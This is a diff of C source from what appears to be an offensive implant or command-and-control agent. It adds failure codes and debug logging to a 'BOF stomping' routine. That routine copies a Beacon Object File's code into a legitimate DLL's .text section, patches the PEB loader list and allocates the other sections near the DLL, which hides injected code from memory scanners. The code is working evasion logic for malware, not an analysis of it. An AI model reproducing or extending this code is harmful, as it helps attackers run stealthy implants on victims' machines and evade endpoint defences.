@@ -13,7 +13,7 @@
 
 /* ========= [ helpers ] ========= */
 
-static VOID StompPatchLdr( BOF_STOMP_SLOT* slot ) {
+FUNC VOID NaxBofStompPatchLdr( BOF_STOMP_SLOT* slot ) {
     PNAX_PEB    Peb  = NaxCurrentPeb();
     PLIST_ENTRY Head = &Peb->Ldr->InLoadOrderModuleList;
     PLIST_ENTRY Cur  = Head->Flink;
@@ -79,7 +79,7 @@ static BOOL StompInitSlot( PNAX_INSTANCE Nax, PWCHAR dllName, BOF_STOMP_SLOT* sl
                     MmCopy( slot->PdataBackup, slot->PdataBase, exDir->Size );
             }
 
-            StompPatchLdr( slot );
+            NaxBofStompPatchLdr( slot );
 
             NaxDbg( Nax, "[bof-stomp] slot: dll=%p .text=%p cap=%u", hDll, slot->TextBase, slot->TextCap );
             return TRUE;
@@ -161,8 +161,11 @@ FUNC VOID NaxBofStompInit( PNAX_INSTANCE Nax ) {
 FUNC BOOL NaxBofStompAlloc( PNAX_INSTANCE Nax, PBYTE bof, PCOF_HEADER hdr,
                              PCOF_SECTION sections, PVOID* mapSections,
                              PVOID* mf_out ) {
-    if ( !Nax->Config.BofStomp || !Nax->BofStompPool.Initialized )
+    if ( !Nax->Config.BofStomp || !Nax->BofStompPool.Initialized ) {
+        Nax->BofStompPool.LastStompFail = STOMP_FAIL_DISABLED;
+        NaxDbg( Nax, "[bof-stomp] disabled (config=%d init=%d)", (INT)Nax->Config.BofStomp, (INT)Nax->BofStompPool.Initialized );
         return FALSE;
+    }
 
     /* Find the .text section index in the COFF */
     INT textIdx = -1;
@@ -178,8 +181,11 @@ FUNC BOOL NaxBofStompAlloc( PNAX_INSTANCE Nax, PBYTE bof, PCOF_HEADER hdr,
             break;
         }
     }
-    if ( textIdx < 0 || textNeed == 0 )
+    if ( textIdx < 0 || textNeed == 0 ) {
+        Nax->BofStompPool.LastStompFail = STOMP_FAIL_NO_TEXT;
+        NaxDbg( Nax, "[bof-stomp] no .text section in COFF (idx=%d need=%u)", textIdx, textNeed );
         return FALSE;
+    }
 
     /* Pick a slot: SmSlot (resident BOF), sync (no job on this thread), or async */
     NAX_JOB* curJob = NaxFindCurrentJob( Nax );
@@ -210,14 +216,18 @@ FUNC BOOL NaxBofStompAlloc( PNAX_INSTANCE Nax, PBYTE bof, PCOF_HEADER hdr,
     }
 
     if ( !slot ) {
-        NaxDbg( Nax, "[bof-stomp] no slot available (need=%u) -> fallback", textNeed );
+        BYTE reason = Nax->BofStompPool.SmStompReq ? STOMP_FAIL_SM_GATE : STOMP_FAIL_NO_SLOT;
+        Nax->BofStompPool.LastStompFail = reason;
+        NaxDbg( Nax, "[bof-stomp] no slot (need=%u smReq=%d curJob=%p) -> fallback",
+                textNeed, (INT)Nax->BofStompPool.SmStompReq, curJob );
         return FALSE;
     }
 
     /* Stomp .text into DLL's .text section */
     DWORD old = 0;
     if ( !Nax->Kernel32.VirtualProtect( slot->TextBase, slot->TextCap, PAGE_READWRITE, &old ) ) {
-        NaxDbg( Nax, "[bof-stomp] VirtualProtect RW failed" );
+        Nax->BofStompPool.LastStompFail = STOMP_FAIL_VP_RW;
+        NaxDbg( Nax, "[bof-stomp] VirtualProtect RW failed (addr=%p size=%u)", slot->TextBase, slot->TextCap );
         return FALSE;
     }
 
@@ -239,6 +249,7 @@ FUNC BOOL NaxBofStompAlloc( PNAX_INSTANCE Nax, PBYTE bof, PCOF_HEADER hdr,
 
         PVOID base = StompAllocNear( Nax, slot, (SIZE_T)need + 16, PAGE_READWRITE );
         if ( !base ) {
+            Nax->BofStompPool.LastStompFail = STOMP_FAIL_NEAR_SEC;
             NaxDbg( Nax, "[bof-stomp] near-alloc failed sec[%d]", (INT)i );
             for ( UINT16 j = 0; j < i; j++ ) {
                 if ( (INT)j != textIdx && mapSections[j] ) {
@@ -264,6 +275,7 @@ FUNC BOOL NaxBofStompAlloc( PNAX_INSTANCE Nax, PBYTE bof, PCOF_HEADER hdr,
     /* Allocate mapFunctions near the DLL */
     PVOID mf = StompAllocNear( Nax, slot, 4096, PAGE_READWRITE );
     if ( !mf ) {
+        Nax->BofStompPool.LastStompFail = STOMP_FAIL_NEAR_MF;
         NaxDbg( Nax, "[bof-stomp] mapFunctions near-alloc failed" );
         for ( UINT16 j = 0; j < hdr->NumberOfSections && j < BOF_MAX_SECTIONS; j++ ) {
             if ( (INT)j != textIdx && mapSections[j] ) {
@@ -292,6 +304,7 @@ FUNC BOOL NaxBofStompAlloc( PNAX_INSTANCE Nax, PBYTE bof, PCOF_HEADER hdr,
     }
 
     slot->InUse = TRUE;
+    Nax->BofStompPool.LastStompFail = STOMP_FAIL_NONE;
     if ( curJob )
         curJob->StompSlotIdx = slotIdx;
 
